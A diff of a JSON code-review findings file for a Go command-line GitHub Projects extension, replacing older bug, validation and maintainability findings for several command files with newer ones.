-          "description": "Issues are added to the project before the --apply field names and values are checked against the fetched project fields",
-          "recommendation": "Validate before adding"
+          "description": "--dry-run returns before the checkFieldWrite pre-check in applyIntake. `intake --dry-run --apply=status:bogus` prints 'Would add N issue(s)' and succeeds, while the same --apply without --dry-run is refused with 'nothing was added to the project'.",
+          "recommendation": "When --apply is given with --dry-run, fetch the project fields and run the same checkFieldWrite validation before printing the preview."
         },
         {
           "file": "cmd/intake.go",
-          "lines": "358-364",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "The empty --json result omits the 'status' member that every other intake document has",
-          "recommendation": "Emit it through outputIntakeJSON"
-        },
-        {
-          "file": "cmd/intake.go",
-          "lines": "450-452",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "Titles are measured and cut by bytes, so non-ASCII titles are truncated far short of 50 characters",
-          "recommendation": "Use the rune-aware truncateString"
-        },
-        {
-          "file": "cmd/intake.go",
-          "lines": "496-528",
+          "lines": "521-536",
           "category": "maintainability",
           "class": "refactoring-opportunity",
           "severity": "info",
-          "description": "filterIntakeByLabel is used only by tests, and both filters use goto to leave nested loops",
-          "recommendation": "Remove the dead function; use a labeled continue"
-        },
-        {
-          "file": "cmd/intake.go",
-          "lines": "532-554",
-          "category": "error-handling",
-          "class": "missing-error-handling",
-          "severity": "medium",
-          "description": "Malformed --apply pairs (status=done, priority) are silently discarded and the apply proceeds with config defaults",
-          "recommendation": "Refuse a pair that is not key:value"
+          "description": "filterIntakeByLabel is called only from intake_test.go. Label filtering is done server-side by SearchIntakeCandidates, so this is dead production code.",
+          "recommendation": "Remove the function and its tests."
         }
       ],
       "issueRefs": [
@@ -941,73 +855,37 @@
       ]
     },
     "cmd/list.go": {
-      "contentHash": "sha256:6ce5853e2ac64184f3e859ae61839b2dbf18d6bf5d0b6b54bed5a4dd9fd63b35",
+      "contentHash": "sha256:b9f26f3a3e86a9882b98accd039c7e63b65cdaf54b4f3653309780732b67356d",
       "status": "flagged",
-      "reviewedAt": "2026-12-28",
-      "findingCount": 7,
+      "reviewedAt": "2026-12-29",
+      "findingCount": 2,
       "findings": [
         {
           "file": "cmd/list.go",
-          "lines": "99-99",
-          "category": "documentation",
-          "class": "docs-or-spec-accuracy",
-          "severity": "low",
-          "description": "--state help says open or closed, but 'all' is also accepted",
-          "recommendation": "Name all three"
-        },
-        {
-          "file": "cmd/list.go",
-          "lines": "356-360",
-          "category": "error-handling",
-          "class": "missing-error-handling",
-          "severity": "medium",
-          "description": "--jq without --json is silently ignored and the table is printed",
-          "recommendation": "Refuse --jq without --json"
-        },
-        {
-          "file": "cmd/list.go",
-          "lines": "431-465",
+          "lines": "276-281",
           "category": "correctness",
           "class": "cheap-workaround",
           "severity": "medium",
-          "description": "--branch and --no-branch compare the literal field names Branch and Release, so a configured branch field with another name matches nothing, or everything under --no-branch",
-          "recommendation": "Use the configured branch field name"
+          "description": "list passes the raw mapping (cfg.GetFieldNameOr(\"branch\", \"\")) to isBranchField instead of customBranchMapping(cfg). With the default mapping \"Branch\" on a Release-only board, only \"Branch\" matches. `list --branch X` then returns nothing and `list --no-branch` returns every issue, including those assigned through the Release field that move and create write. This contradicts the rule in fieldnames.go that the default mapping still stands for Release. cmd/view.go (outside this shard) reads the mapping the same way.",
+          "recommendation": "Use customBranchMapping(cfg) here, so the default mapping falls back to Branch then Release, or resolve the field from the project fields. Add a test for a Release board with the default mapping."
         },
         {
           "file": "cmd/list.go",
-          "lines": "509-523",
+          "lines": "1036-1046",
           "category": "correctness",
           "class": "cheap-workaround",
           "severity": "medium",
-          "description": "filterByHasSubIssues rebuilds the list by ranging over a map of repositories, so order, and what --limit keeps, change between runs when items span repositories",
-          "recommendation": "Filter the original slice in order"
+          "description": "jq output already ends with a newline and Fprintln adds another. `list --json=number --jq='.items[].number'` emits a trailing empty line, so line counts and line-by-line consumers see one extra, empty record.",
+          "recommendation": "Write data with out.Write or Fprint, without the added newline."
         },
         {
           "file": "cmd/list.go",
-          "lines": "542-545",
-          "category": "naming",
-          "class": "convention-or-naming",
-          "severity": "low",
-          "description": "'No issues found' goes through cmd.Println (stderr when no writer is set) while the table goes to stdout",
-          "recommendation": "Write to cmd.OutOrStdout()"
-        },
-        {
-          "file": "cmd/list.go",
-          "lines": "573-576",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "Titles are measured and cut by bytes, so non-ASCII titles are truncated far short of 50 characters",
-          "recommendation": "Use the rune-aware truncateString"
-        },
-        {
-          "file": "cmd/list.go",
-          "lines": "606-639",
+          "lines": "613-646",
           "category": "maintainability",
-          "class": "maintainability-risk",
-          "severity": "medium",
-          "description": "outputJSON and filterByEmptyField are used only by tests; outputJSON duplicates the production JSON shaping, so tests can pass while filterListJSONFields differs",
-          "recommendation": "Remove them and test the production path"
+          "class": "refactoring-opportunity",
+          "severity": "info",
+          "description": "outputJSON (with JSONOutput and JSONItem) and filterByEmptyField (lines 387-403) are called only by tests. list builds its JSON through filterListJSONFields, so the tests of outputJSON do not cover what users get.",
+          "recommendation": "Remove them and point the tests at outputListJSON and filterByEmptyBranchField."
         }
       ],
       "issueRefs": [
@@ -1026,91 +904,55 @@
       ]
     },
     "cmd/move.go": {
-      "contentHash": "sha256:3f682b75cfe8b5d19e85cb84ca7d683346b8d49d4545e1c7838c79e2cfb951a5",
+      "contentHash": "sha256:15fcadf42e4d2140d7dacab9736038ed7687577a402248e77885da6114ba1959",
       "status": "flagged",
-      "reviewedAt": "2026-12-25",
-      "findingCount": 9,
+      "reviewedAt": "2026-12-29",
+      "findingCount": 5,
       "findings": [
         {
           "file": "cmd/move.go",
-          "lines": "252-266",
+          "lines": "978-995",
           "category": "correctness",
           "class": "cheap-workaround",
           "severity": "medium",
-          "description": "Index keys are built from the repository owner and name that GitHub returns (nameWithOwner, in canonical casing), but lookups use the casing from the argument, --repo or configuration. GitHub names are case-insensitive, so 'move owner/repo#5' against Owner/Repo gets a successful targeted query and then reports '#5: not in project'.",
-          "recommendation": "Lowercase owner and repo inside moveItemKey, and use moveItemKey in processParentSubIssues (line 1194) instead of its own Sprintf."
+          "description": "syncAssignedLabel removes the 'assigned' label only when plan.clearRelease is set, which only --backlog does. `move 42 --clear branch` (or `--clear release`) clears the branch field but leaves the open issue labelled 'assigned', out of step with the field. `move 42 --backlog` removes it.",
+          "recommendation": "Also remove the label when plan.clearFields contains the configured branch field name, under the same open-issue condition, and test `--clear branch` for the label removal."
         },
         {
           "file": "cmd/move.go",
-          "lines": "964-976",
+          "lines": "819-827",
           "category": "correctness",
           "class": "cheap-workaround",
           "severity": "medium",
-          "description": "syncAssignedLabel removes the 'assigned' label only for --backlog (plan.clearRelease). Clearing the branch field with --clear branch or --clear release empties the field but leaves the label, so the label and the board disagree.",
-          "recommendation": "Treat a branch field name in plan.clearFields the same as clearRelease when syncing the label."
+          "description": "applyToIssue returns false if any one write fails, even when earlier writes succeeded. executeMove then skips syncAssignedLabel and does not count the issue as updated. Failing case: `move 42 --branch X --clear priority`, where the branch is set but the clear fails (or a batch sets the branch but not the priority). The issue gets no 'assigned' label. For a single issue, failures.result receives updatedCount 0 and reports a total failure although a field was changed.",
+          "recommendation": "Return per-write outcomes from applyToIssue. Sync the label whenever the branch write or clear succeeded, and treat an issue with any successful write as partial success rather than nothing changed."
         },
         {
           "file": "cmd/move.go",
-          "lines": "801-809",
+          "lines": "307-313",
           "category": "correctness",
           "class": "cheap-workaround",
           "severity": "medium",
-          "description": "syncAssignedLabel runs only when every write succeeded. If the branch field was set (or cleared by --backlog) but another write on the issue failed, such as priority or a --clear field, the label is skipped and that omission is not reported.",
-          "recommendation": "Sync the label whenever the branch write itself succeeded, or record the skipped label sync in failures."
+          "description": "The index is keyed by the repository's canonical owner/name from the API (moveItemIndex.add, lines 257-267), but the lookup uses the casing typed in the argument, --repo or the config, compared exactly. GitHub names are case-insensitive, so if the canonical repository is `acme/app`, `move Acme/App#5 --status done` (or a config repository written `Acme/App`) reports '#5: not in project' for an issue that is on the board.",
+          "recommendation": "Lowercase owner and repo in moveItemKey (also use it in processParentSubIssues, line 1212, instead of the inline Sprintf), and add a mixed-case test."
         },
         {
           "file": "cmd/move.go",
-          "lines": "642-645",
+          "lines": "626-650",
+          "category": "correctness",
+          "class": "advisory-channel",
+          "severity": "low",
+          "description": "moveValidation.results is keyed by issue number alone, while a move can span repositories (owner/repo#N arguments or cross-repo sub-issues). With a/x#7 failing validation and b/y#7 passing, the later entry overwrites the earlier, so the dry-run list shows both as passing (or both as failing), contradicting the 'Validation would FAIL' summary. The summary's 'Issue #7' does not say which repository.",
+          "recommendation": "Key results by moveItemKey(owner, repo, number), and include the repository in the displayed reference when the issues span more than one."
+        },
+        {
+          "file": "cmd/move.go",
+          "lines": "661-664",
           "category": "documentation",
           "class": "docs-or-spec-accuracy",
           "severity": "low",
-          "description": "The comment says --force implies --yes (#778), but previewMove (line 707) checks only opts.yes. A multi-issue or --recursive move with --force and no --yes is refused with 'use --yes'. The implication holds only for single-issue moves, which never ask.",
-          "recommendation": "Correct the comment to say that bulk moves still need --yes, or honor opts.force in previewMove if #778 intends that."
-        },
-        {
-          "file": "cmd/move.go",
-          "lines": "595-613",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "Active releases are discovered from the first issue's repository only and applied to every issue. In a cross-repository move, other issues are validated against the wrong repository's branch trackers.",
-          "recommendation": "Discover active releases once per distinct repository and pass the matching list to buildValidationContext."
-        },
-        {
-          "file": "cmd/move.go",
-          "lines": "607-631",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "validation.results is keyed by issue number only. In a cross-repository or recursive move, two issues with the same number overwrite each other's status, so the dry-run preview can show FAIL or PASS against the wrong one.",
-          "recommendation": "Key the results by moveItemKey(info.Owner, info.Repo, info.Number) and include the repository in validation messages."
-        },
-        {
-          "file": "cmd/move.go",
-          "lines": "304-343",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "Targets are never de-duplicated. Repeating an argument, or passing a parent and its child with --recursive, lists and writes the same issue twice and inflates the updated, skipped and failed counts.",
-          "recommendation": "Keep a seen set keyed by moveItemKey while appending roots and sub-issues."
-        },
-        {
-          "file": "cmd/move.go",
-          "lines": "1197-1206",
-          "category": "maintainability",
-          "class": "maintainability-risk",
-          "severity": "medium",
-          "description": "For every sub-issue not already indexed, GetIssue is called one at a time and its error is discarded. collectMoveSubIssues then batch-fetches the same sub-issues and overwrites Body, IssueID and State for those on the project, so the per-issue calls are redundant N+1 requests whose failures are silent.",
-          "recommendation": "Remove the GetIssue fallback and rely on the batch enrichment. If it is kept, report its errors."
-        },
-        {
-          "file": "cmd/move.go",
-          "lines": "123",
-          "category": "error-handling",
-          "class": "missing-error-handling",
-          "severity": "medium",
-          "description": "--depth is not validated. With --recursive --depth 0 or a negative value, only the roots are updated and no message says sub-issues were skipped.",
-          "recommendation": "Reject a depth below 1 in validateMoveFlags when --recursive is set."
+          "description": "The comment says --force implies --yes, but no code sets opts.yes from opts.force. previewMove (line 726) checks only opts.yes, so `move 1 2 --status done --force` (or --recursive --force) fails with 'use --yes to confirm bulk update'. The statement holds only for a single-issue move, which has no confirmation at all.",
+          "recommendation": "Reword the comment to say that --force needs no extra confirmation for the checkbox bypass, but a bulk update still needs --yes. Alternatively, make previewMove honor --force if that is the intended contract."
         }
       ],
       "issueRefs": [
@@ -1147,55 +989,19 @@
       ]
     },
     "cmd/split.go": {
-      "contentHash": "sha256:6230f8ac434327a8ec5ad17ea31c486c4c652c25dc6155f1aa79c17e879eec82",
+      "contentHash": "sha256:331c5a6f39501dc22782904e2546f4ef79e6babfffdfc759bd68a32d4e70dd81",
       "status": "flagged",
-      "reviewedAt": "2026-12-28",
-      "findingCount": 5,
+      "reviewedAt": "2026-12-29",
+      "findingCount": 1,
       "findings": [
         {
           "file": "cmd/split.go",
-          "lines": "72-75",
-          "category": "naming",
-          "class": "convention-or-naming",
-          "severity": "low",
-          "description": "split rejects '#123' as an issue number while view and other commands accept it",
-          "recommendation": "Use parseIssueNumber"
-        },
-        {
-          "file": "cmd/split.go",
-          "lines": "111-115",
+          "lines": "227-246",
           "category": "correctness",
           "class": "cheap-workaround",
           "severity": "medium",
-          "description": "split does not apply the requireResolvedIssue guard the sub commands use; with an empty parent ID every sub-issue is created before the links fail",
-          "recommendation": "Apply the guard before creating"
-        },
-        {
-          "file": "cmd/split.go",
-          "lines": "119-136",
-          "category": "error-handling",
-          "class": "missing-error-handling",
-          "severity": "medium",
-          "description": "Task arguments given together with --from are silently ignored",
-          "recommendation": "Refuse the combination"
-        },
-        {
-          "file": "cmd/split.go",
-          "lines": "125-125",
-          "category": "naming",
-          "class": "convention-or-naming",
-          "severity": "low",
-          "description": "--from <file> reads without the 1MB limit every other body or file input applies",
-          "recommendation": "Use readLimitedFile"
-        },
-        {
-          "file": "cmd/split.go",
-          "lines": "238-292",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "The --json output emits null for 'failed' on a clean run and for 'tasks' when there are none, while linkFailed is normalized to []",
-          "recommendation": "Normalize both slices"
+          "description": "parseChecklist matches unchecked boxes anywhere in the text, including inside fenced or indented code blocks. The checkbox gates elsewhere exclude these with stripCodeBlocks (cmd/validation.go). Failing case: an issue body with a markdown example in a code fence containing `- [ ] Example task`, run with `split N --from=body`, creates a real sub-issue for the example. `--from=<file>` behaves the same way.",
+          "recommendation": "Run the text through stripCodeBlocks before matching, and add a test with a fenced checklist."
         }
       ],
       "issueRefs": [
@@ -1210,91 +1016,64 @@
       ]
     },
     "cmd/sub.go": {
-      "contentHash": "sha256:c170ab026339fe07982dc884e65a95edf09269f295b1e18d8389f7fbedeb911c",
+      "contentHash": "sha256:9ed13f8459e87a0ef147d49176bda6b4611ee26847e32e1b9bae5f176a6b68b5",
       "status": "flagged",
-      "reviewedAt": "2026-12-28",
-      "findingCount": 9,
+      "reviewedAt": "2026-12-29",
+      "findingCount": 5,
       "findings": [
         {
           "file": "cmd/sub.go",
-          "lines": "558-558",
+          "lines": "1231-1236",
           "category": "correctness",
           "class": "cheap-workaround",
           "severity": "medium",
-          "description": "Cross-repo detection is case-sensitive, so --repo Owner/Repo for the parent's own repository drops label and milestone inheritance",
-          "recommendation": "Compare with EqualFold"
+          "description": "When siblings exist but --state or the filter leaves none, the table prints 'No sibling issues found.'. For example, `sub list 10 --relation siblings --state closed` with only open siblings says there are none. The Children section separates this case with 'No matching sub-issues.'.",
+          "recommendation": "Keep the unfiltered sibling count in SubListResult (also under --relation all) and print 'No matching sibling issues.' when it is above zero."
         },
         {
           "file": "cmd/sub.go",
-          "lines": "612-621",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "--dry-run says it resolves labels and milestone but checks neither",
-          "recommendation": "Resolve them, or change the flag help"
-        },
-        {
-          "file": "cmd/sub.go",
-          "lines": "632-638",
+          "lines": "1449-1455",
           "category": "error-handling",
-          "class": "missing-error-handling",
+          "class": "cheap-workaround",
           "severity": "medium",
-          "description": "When linking fails after the issue was created, sub create returns a plain error rather than PartialSuccessError, and silently skips --project",
-          "recommendation": "Return PartialSuccessError naming both steps"
+          "description": "Any RemoveSubIssue error containing 'not found' is rewritten as 'not a sub-issue of #N' and the original error is dropped. A not-found failure with another cause, such as an HTTP 404 or an unresolved resource from missing access, is reported as a missing link.",
+          "recommendation": "Match only the specific not-a-sub-issue message, or include the original error in the rewritten line."
         },
         {
           "file": "cmd/sub.go",
-          "lines": "676-678",
+          "lines": "1254-1266",
           "category": "correctness",
           "class": "cheap-workaround",
           "severity": "medium",
-          "description": "The confirmation prints 'Milestone: X' from the request although an unknown milestone was only warned about and not set",
-          "recommendation": "Print what was set"
+          "description": "Repository names are compared case-sensitively, although GitHub ignores case (sub create uses EqualFold for this, #1153). refRepo comes from the owner/repo the user typed (GetIssue copies them), so `sub list 10 --repo Owner/Repo` marks every same-repository child as cross-repo. sub add does the same at line 218 for `sub add Owner/Repo#10 owner/repo#15`.",
+          "recommendation": "Compare with strings.EqualFold here, in outputSubListTable and in the isCrossRepo check at line 218."
         },
         {
           "file": "cmd/sub.go",
-          "lines": "844-857",
+          "lines": "1047-1125",
           "category": "maintainability",
           "class": "maintainability-risk",
           "severity": "medium",
-          "description": "The default-repository resolution block is copied three times",
-          "recommendation": "Extract one helper"
+          "description": "outputSubListJSON and outputSubListTable are called only from tests. The command uses outputSubListJSONExtended and outputSubListTableExtended. The old renderers duplicate the newer logic, and their tests cover output that users never see.",
+          "recommendation": "Delete the two unused renderers and move any still-relevant tests to the Extended functions."
         },
         {
           "file": "cmd/sub.go",
-          "lines": "932-940",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "--limit truncates children before the progress line and JSON summary are computed, as --state also does, so the counts are not the parent's",
-          "recommendation": "Count before filtering"
-        },
-        {
-          "file": "cmd/sub.go",
-          "lines": "1003-1081",
+          "lines": "438-438",
           "category": "maintainability",
-          "class": "maintainability-risk",
-          "severity": "medium",
-          "description": "outputSubListJSON and outputSubListTable are used only by tests while production uses the Extended versions",
-          "recommendation": "Remove them and test the production path"
+          "class": "refactoring-opportunity",
+          "severity": "info",
+          "description": "printSubCreateDryRun takes a cfg *config.Config parameter that its body never uses.",
+          "recommendation": "Remove the parameter and the argument at line 616."
         },
         {
           "file": "cmd/sub.go",
-          "lines": "1126-1170",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "sub list --json counts only children (--relation siblings reports 0) and omits empty children and siblings keys",
-          "recommendation": "Emit empty arrays and count what is shown"
-        },
-        {
-          "file": "cmd/sub.go",
-          "lines": "1431-1434",
-          "category": "error-handling",
-          "class": "missing-error-handling",
-          "severity": "medium",
-          "description": "Any 'not found' error from RemoveSubIssue is reported as 'not a sub-issue', hiding permission and lookup failures",
-          "recommendation": "Match only the not-linked message and keep the cause"
+          "lines": "1028-1045",
+          "category": "documentation",
+          "class": "docs-or-spec-accuracy",
+          "severity": "low",
+          "description": "The exported types SubListParent, SubListItem and SubListSummary have no doc comments. SubListIssueJSON and SubListParentJSON (lines 1136-1148) have none either.",
+          "recommendation": "Add a Go doc comment to each exported type."
         }
       ],
       "issueRefs": [
@@ -1314,64 +1093,46 @@
       ]
     },
     "cmd/triage.go": {
-      "contentHash": "sha256:0d6434328eebac9225d881835708561e1c7769c007374ac2525ae76c71d15641",
+      "contentHash": "sha256:95f3855a18d9bbbef307a03a827d062bd4a00b1c8b782cb440327ebd495e3a0d",
       "status": "flagged",
-      "reviewedAt": "2026-12-28",
-      "findingCount": 6,
+      "reviewedAt": "2026-12-29",
+      "findingCount": 2,
       "findings": [
         {
           "file": "cmd/triage.go",
-          "lines": "113-145",
-          "category": "error-handling",
-          "class": "missing-error-handling",
-          "severity": "medium",
-          "description": "--apply given with a config name is silently ignored, as is a config name given with --query",
-          "recommendation": "Refuse the combination"
-        },
-        {
-          "file": "cmd/triage.go",
-          "lines": "573-575",
-          "category": "error-handling",
-          "class": "missing-error-handling",
-          "severity": "medium",
-          "description": "When every repository fails the returned error drops the causes, which callers cannot inspect with errors.Is",
-          "recommendation": "Wrap the first cause"
-        },
-        {
-          "file": "cmd/triage.go",
-          "lines": "651-661",
+          "lines": "619-623",
           "category": "correctness",
           "class": "cheap-workaround",
           "severity": "medium",
-          "description": "Fields are applied, listed and described by ranging over maps: which fields get written before a failure, and the listing order, differ between runs",
-          "recommendation": "Sort the keys"
+          "description": "Search results are re-checked with matchesTriageQuery against issue.Labels, but the search query returns only labels(first: 20). An issue with more than 20 labels whose label:X match falls beyond the first 20 was matched by GitHub and is then silently dropped here. It is neither processed nor reported.",
+          "recommendation": "Skip the positive-label cross-check for Search API results, or fetch all labels before checking."
         },
         {
           "file": "cmd/triage.go",
-          "lines": "666-678",
-          "category": "naming",
-          "class": "convention-or-naming",
-          "severity": "low",
-          "description": "ensureIssueInProject's 'already' branch returns exactly what the fallthrough returns, and its comment describes a lookup that does not exist",
-          "recommendation": "Remove the branch"
-        },
-        {
-          "file": "cmd/triage.go",
-          "lines": "845-869",
-          "category": "error-handling",
-          "class": "missing-error-handling",
+          "lines": "177-189",
+          "category": "correctness",
+          "class": "cheap-workaround",
           "severity": "medium",
-          "description": "Malformed --apply pairs are silently dropped, yet every matching issue is still added to the project and reported processed",
-          "recommendation": "Refuse a pair that is not key:value"
+          "description": "Dry run returns before checkTriageFields, both here and in runAdHocTriage (878-892). With an unknown field or option, for example `--apply status:nosuch --dry-run`, the preview prints \"Would process N issue(s)\" with the actions and exits 0. The real run then refuses with \"nothing was changed\".",
+          "recommendation": "Run checkTriageFields before the dry-run branch in both paths."
         },
         {
           "file": "cmd/triage.go",
-          "lines": "845-869",
+          "lines": "707-717",
           "category": "maintainability",
-          "class": "maintainability-risk",
-          "severity": "medium",
-          "description": "parseTriageApplyFields is a copy of intake's parseApplyFields; a fix to one must be repeated in the other",
-          "recommendation": "Share one parser"
+          "class": "refactoring-opportunity",
+          "severity": "info",
+          "description": "SetProjectItemField fetches the project's fields on every call, so triage refetches them once per issue per field, although checkTriageFields has already fetched them. The API layer provides SetProjectItemFieldWithFields for bulk operations.",
+          "recommendation": "Fetch the fields once, pass them to applyTriageRules and use SetProjectItemFieldWithFields."
+        },
+        {
+          "file": "cmd/triage.go",
+          "lines": "722-734",
+          "category": "maintainability",
+          "class": "refactoring-opportunity",
+          "severity": "info",
+          "description": "Both branches of the \"already\" check in ensureIssueInProject return the same values. The comments describe a lookup of the existing item that does not exist.",
+          "recommendation": "Remove the branch and the string match, and return the AddIssueToProject result directly."
         }
       ],
       "issueRefs": [
@@ -1388,19 +1149,19 @@
       ]
     },
     "cmd/validation.go": {
-      "contentHash": "sha256:d0ddcbdd78f62c157bddcf21b1dbc1ff2f911a8862ace560fcd4e2c2bef108eb",
+      "contentHash": "sha256:436ffceea2b2bed892a944e584ece9674e58721929bc18e3774762dafc578e46",
       "status": "flagged",
-      "reviewedAt": "2026-12-25",
-      "findingCount": 3,
+      "reviewedAt": "2026-12-29",
+      "findingCount": 2,
       "findings": [
         {
           "file": "cmd/validation.go",
-          "lines": "56-70",
-          "category": "error-handling",
-          "class": "missing-error-handling",
+          "lines": "620-631",
+          "category": "correctness",
+          "class": "cheap-workaround",
           "severity": "medium",
-          "description": "When there is more than one validation failure, Error() prints only each Message and drops every Suggestion. A batch move therefore loses the remediation advice (the branch command, the --force hint, the list of available branches) that a single failure shows.",
-          "recommendation": "Include each error's Suggestion, or a de-duplicated set of them, in the multi-error output."
+          "description": "workflowStatus maps a board option back to done or in_review even when the same option also stands for an earlier status. On a board with fewer columns, where in_review and in_progress both map to \"In progress\", `move --status in_progress` passes \"In progress\". This returns in_review, so starting work on an issue with unchecked boxes or an empty body is refused. startsWorkFromBacklog was written to handle such many-to-one mappings (#1108); this function does not.",
+          "recommendation": "Pass the requested status alias into validation, or apply the done/in_review rules only when the option does not also stand for backlog, ready or in_progress. Add a test with a shared option."
         },
         {
           "file": "cmd/validation.go",
@@ -1408,26 +1169,8 @@
           "category": "correctness",
           "class": "cheap-workaround",
           "severity": "medium",
-          "description": "stripCodeBlocks does not handle HTML comments. A \"- [ ]\" line inside <!-- ... -->, common in issue templates, is not rendered by GitHub but is still counted as an unchecked criterion and blocks in_review and done. The user can only clear it by editing hidden text or using --force.",
-          "recommendation": "Exclude HTML comment regions (outside code blocks) before matching checkboxes."
-        },
-        {
-          "file": "cmd/validation.go",
-          "lines": "582-589",
-          "category": "maintainability",
-          "class": "refactoring-opportunity",
-          "severity": "info",
-          "description": "countCodeBlockCheckboxes is referenced only by tests within cmd/, as are countUncheckedBoxes and getUncheckedItems. The doc comment says it counts boxes in code blocks for informational messages, but no such message uses it, and because stripCodeBlocks also removes blockquotes it counts quoted boxes too.",
-          "recommendation": "Remove the test-only helpers, or correct the comment to say blockquoted boxes are included."
-        },
-        {
-          "file": "cmd/validation.go",
-          "lines": "120",
-          "category": "maintainability",
-          "class": "convention-or-naming",
-          "severity": "low",
-          "description": "A user-facing error suggestion includes an instruction addressed to a specific AI tool (\"Claude: Review GitHub-Workflow rules before using --force.\"). Every user of the public extension sees it, and it refers to rules most of them do not have.",
-          "recommendation": "Remove the line or make it configurable."
+          "description": "stripCodeBlocks does not remove HTML comments, which GitHub does not render. A body holding \"<!--\\n- [ ] example criterion\\n-->\" (common in issue templates) counts an unchecked box the user cannot see, and the move to in_review or done is refused.",
+          "recommendation": "Exclude HTML comment spans that are outside code blocks before matching checkboxes, or document that commented checkboxes count."
         }
       ],
       "issueRefs": [
@@ -1442,64 +1185,19 @@
       ]
     },
     "cmd/view.go": {
-      "contentHash": "sha256:18732282d424e6eb6667bed71c3b262e2b248f0b5ae00fe388b6649b7a375a3f",
+      "contentHash": "sha256:a52aec59a7d54bfa2a27df67f32138f7dfc2ba3655254b12b1fbe5ef15ed15e1",
       "status": "flagged",
-      "reviewedAt": "2026-12-28",
-      "findingCount": 5,
+      "reviewedAt": "2026-12-29",
+      "findingCount": 1,
       "findings": [
         {
           "file": "cmd/view.go",
-          "lines": "521-566",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "--body-file with --body-stdout, and --comments with either, silently ignore the second flag",
-          "recommendation": "Refuse conflicting combinations"
-        },
-        {
-          "file": "cmd/view.go",
-          "lines": "786-828",
+          "lines": "302-317",
           "category": "maintainability",
-          "class": "refactoring-opportunity",
-          "severity": "info",
-          "description": "JSON shape is inconsistent: empty status/priority/branch are null, empty milestone/subIssues/comments are omitted",
-          "recommendation": "Pick one convention"
-        },
-        {
-          "file": "cmd/view.go",
-          "lines": "806-812",
-          "category": "correctness",
-          "class": "cheap-workaround",
+          "class": "maintainability-risk",
           "severity": "medium",
-          "description": "--json branch reads only the exact key 'Branch', while status and priority match the configured field ignoring case and validation falls back to Release",
-          "recommendation": "Use viewFieldValue with the configured branch field"
-        },
-        {
-          "file": "cmd/view.go",
-          "lines": "1047-1064",
-          "category": "security",
-          "class": "security-hardening",
-          "severity": "high",
-          "description": "view --body-file writes tmp/issue-N.md with os.WriteFile, which follows symlinks: a cloned repository can ship tmp, or that file, as a link to a file outside the project, and the command overwrites it with issue text that the repository's owner controls",
-          "recommendation": "Refuse a tmp directory or target file that is a link, as create --template does for .github/ISSUE_TEMPLATE"
-        },
-        {
-          "file": "cmd/view.go",
-          "lines": "1091-1121",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "Issue references accept only github.com URLs, so an Enterprise issue URL is refused as an invalid reference although Enterprise hosts are supported",
-          "recommendation": "Accept the URL path on any configured host"
-        },
-        {
-          "file": "cmd/view.go",
-          "lines": "1284-1302",
-          "category": "error-handling",
-          "class": "missing-error-handling",
-          "severity": "medium",
-          "description": "jq's run error is returned unwrapped, so a missing jq surfaces as a bare exec error; output goes to os.Stdout rather than the command writer",
-          "recommendation": "Wrap the error; pass the writer"
+          "description": "The flag rules (--jq requires --json, --template unsupported, --json with --comments) are written twice, here and in runViewWithDeps (lines 498-531), so the copies must change together. The --template message already differs between them. Both run only after the API client is created and GetProject is called, so a bad combination such as `view 42 --jq .x` makes a network request before being rejected, and an API failure can hide the usage error.",
+          "recommendation": "Move the checks into one validateViewFlags(opts, refCount) function, called from runViewWithConfig before newClient()."
         }
       ],
       "issueRefs": [
@@ -1574,82 +1272,46 @@
       ]
     },
     "internal/api/mutations.go": {
-      "contentHash": "sha256:5d578e95437d246f3d6da1d3d65b5dd511adfca319469d2162698287bc1d735c",
+      "contentHash": "sha256:dcac8ff4ab633a6e74f0132f364e29bf44908ead85f5c78cb27c93e9fcd8e2eb",
       "status": "flagged",
-      "reviewedAt": "2026-12-24",
-      "findingCount": 8,
+      "reviewedAt": "2026-12-29",
+      "findingCount": 4,
       "findings": [
         {
           "file": "internal/api/mutations.go",
-          "lines": "2018-2068",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "BatchUpdateProjectItemFields validates SINGLE_SELECT, NUMBER and DATE values but never rejects an unsupported DataType such as ITERATION or TITLE. Such an update reaches buildBatchMutationRequest, whose default case (lines 2158-2159) errors for the whole request. Every other valid update in the same chunk of up to 50 is then marked failed (BatchFailed) and never sent.",
-          "recommendation": "Reject any DataType other than SINGLE_SELECT, TEXT, NUMBER and DATE in the validation loop, as a per-update failed result, as SetProjectItemFieldWithFields does for a single write."
-        },
-        {
-          "file": "internal/api/mutations.go",
-          "lines": "185-218",
-          "category": "correctness",
-          "class": "cheap-workaround",
-          "severity": "medium",
-          "description": "types.go says fields with FromCache 'must never drive a mutation' (#917), and ClearProjectItemField and issueFieldEntry enforce this. SetProjectItemFieldWithFields does not check FromCache for ordinary project fields, and neither does BatchUpdateProjectItemFields (lines 2002-2040). Possibly stale cached field and option IDs are therefore written when the live field resolver is unavailable.",
-          "recommendation": "Refuse FromCache fields on both write paths, as ClearProjectItemField does. If cache-driven value writes are intended, narrow the documented rule in types.go and at ClearProjectItemField to say which writes it covers."
-        },
-        {
-          "file": "internal/api/mutations.go",
-          "lines": "1140-1169",
+          "lines": "1141-1158",
           "category": "error-handling",
           "class": "missing-error-handling",
           "severity": "medium",
-          "description": "EnsureLabelExists treats every getLabelID error as 'label does not exist'. An auth, rate-limit, network or validation failure then surfaces as 'label is not a standard label' for custom labels that may well exist, hiding the real cause. For standard labels it triggers a spurious CreateLabel. resolveLabelIDs explicitly avoids this.",
-          "recommendation": "Have getLabelID return a typed or sentinel not-found error. Continue to the defaults and create path only for that error, and return any other error wrapped."
